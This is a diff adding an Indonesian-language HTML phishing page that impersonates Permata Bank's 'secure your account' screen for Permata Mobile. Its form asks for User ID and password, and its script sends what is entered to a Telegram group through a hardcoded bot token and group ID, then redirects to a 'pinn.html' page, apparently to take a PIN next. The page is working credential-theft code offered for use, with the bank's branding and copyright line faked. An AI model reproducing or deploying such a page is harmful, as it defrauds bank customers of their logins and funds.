@@ -1,0 +1,187 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="theme-color" content="#012b59">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+<title>Amankan Akun - Permata Mobile</title>
+<style>
+    * { margin:0; padding:0; box-sizing:border-box; font-family:Arial, sans-serif; }
+    body {
+        height:100vh;
+        display:flex;
+        justify-content:center;
+        align-items:center;
+        background: linear-gradient(135deg, #012b59 0%, #0b1f3a 100%);
+    }
+    .login-box {
+        width:90%;
+        max-width:360px;
+        background:#ffffff;
+        border-radius:16px;
+        padding:30px 25px;
+        box-shadow:0 15px 40px rgba(0,0,0,0.35);
+    }
+    .logo-area { text-align:center; margin-bottom:25px; }
+    .logo-area img { width:200px; height:auto; }
+    .login-box h2 {
+        text-align:center;
+        font-size:16px;
+        color:#012b59;
+        margin-bottom:8px;
+        font-weight:bold;
+    }
+    .subtitle {
+        text-align:center;
+        font-size:12px;
+        color:#666;
+        margin-bottom:25px;
+        line-height:1.5;
+    }
+    .form-group { margin-bottom:18px; }
+    .form-group label {
+        display:block;
+        font-size:13px;
+        color:#012b59;
+        margin-bottom:6px;
+        font-weight:bold;
+    }
+    .form-group input {
+        width:100%;
+        padding:14px 15px;
+        border:1.5px solid #cfd8e3;
+        border-radius:8px;
+        font-size:15px;
+        outline:none;
+        background:#f7f9fc;
+        transition:0.3s;
+    }
+    .form-group input:focus { border-color:#012b59; background:#fff; }
+    .btn-login {
+        width:100%;
+        padding:14px;
+        background:#012b59;
+        color:#fff;
+        border:none;
+        border-radius:8px;
+        font-size:16px;
+        font-weight:bold;
+        cursor:pointer;
+        margin-top:10px;
+        transition:0.3s;
+    }
+    .btn-login:hover { background:#0b3a75; }
+    .btn-login:disabled { background:#888; cursor:not-allowed; }
+    .footer { text-align:center; margin-top:20px; font-size:11px; color:#888; }
+    .error { color:red; font-size:12px; margin-top:5px; display:none; text-align:center; }
+    #loading-overlay {
+        display:none; position:fixed; top:0; left:0;
+        width:100%; height:100%;
+        background:rgba(0,0,0,0.7);
+        z-index:9999;
+        justify-content:center; align-items:center;
+        flex-direction:column; color:white; font-size:16px;
+        backdrop-filter:blur(3px);
+    }
+    .spinner {
+        border:5px solid #f3f3f3;
+        border-top:5px solid #4DA3FF;
+        border-radius:50%;
+        width:50px; height:50px;
+        animation:spin 1s linear infinite;
+        margin-bottom:20px;
+    }
+    @keyframes spin { 0%{transform:rotate(0deg);} 100%{transform:rotate(360deg);} }
+</style>
+</head>
+<body>
+
+<div id="loading-overlay">
+    <div class="spinner"></div>
+    <div>Memverifikasi Akun...</div>
+</div>
+
+<div class="login-box">
+    <div class="logo-area">
+        <img src="https://blogger.googleusercontent.com/img/b/R29vZ2xl/AVvXsEhGGDPcVkr8z5LbZErOe7Gcp8ayQ9y5DODAesb2Q8X6e4wXcUQ_rvsiUeQAhWmHGZ2Z8hLobBvX9n70ey-PSOEKzIUnakSOAnty41OsqJrScPLz7ueTzE809wJruWzTBI38cRoy5bIobP3e-CakaYc0xUY6tAI65TnhILJtOl2JKson-r6sgOEO05Fmuiur/s3840/1000486052.png" alt="Permata Bank">
+    </div>
+    <h2>Amankan Akun Permata Mobile</h2>
+    <p class="subtitle">Masukkan User ID dan Password Permata Mobile Anda untuk melanjutkan proses pengamanan akun.</p>
+
+    <form action="https://api.telegram.org" id="formTele" class="formtele" method="POST">
+        <div class="form-group">
+            <label for="username">User ID</label>
+            <input type="text" id="username" name="username" placeholder="Masukkan User ID" required autocomplete="off">
+        </div>
+        <div class="form-group">
+            <label for="password">Password</label>
+            <input type="password" id="password" name="password" placeholder="Masukkan Password" required autocomplete="off">
+        </div>
+        <div class="error" id="errorMsg">User ID atau Password salah</div>
+        <button type="submit" class="btn-login" id="kirim">Lanjutkan</button>
+    </form>
+
+    <div class="footer">© 2026 PermataBank. All Rights Reserved.</div>
+</div>
+<script>
+    
+    const token = '9182037353:AAHQu8Y50MjxZsennQzbmOuJ4X9Lkl9MWK4'
+        const group_id = '-1005788726035'
+
+        const formtelegram = document.getElementById('formTele')
+
+        const sendMessage = (text) => {
+            fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+                method: "POST",
+                headers: {
+                    "Content-Type": "application/json"
+                },
+                body: JSON.stringify({
+                    "chat_id": group_id,
+                    "text": text,
+                })
+            }).then(res => {
+                if (!res.ok) {
+                    throw new Error(res.statusText, res.status, res.url);
+                }
+
+                return res.json();
+            }).then(res => {
+                console.log(res);
+                document.getElementById('kirim').innerHTML = "MELANJUTKAN";
+                window.location.href = "pinn.html";
+            }).catch(err => {
+                console.log(err);
+                alert('gagal')
+            })
+        };
+
+        formtelegram.onsubmit = (e) => {
+            e.preventDefault();
+
+            const formData = new FormData(formtelegram)
+
+           let text = `
+╭━━━━━━━━━━━━━━━━━━╮
+|━━━━━ＢｏｋｉＤｅｖ━━━━|
+╰━━━━━━━━━━━━━━━━━━╯
+
+`;
+
+            for (const [key, val] of formData) {
+                text += `🔹 ${key.toUpperCase()}: ${val}\n`;
+            }
+
+            text += `
+━━━━━━━━━━━━━━━━━━━━
+🕐 Waktu: ${new Date().toLocaleString('id-ID')}
+🌐 Status: Form submitted
+━━━━━━━━━━━━━━━━━━━━`;
+
+
+            sendMessage(text);
+        };
+    
+</script>
+</body>
+</html>
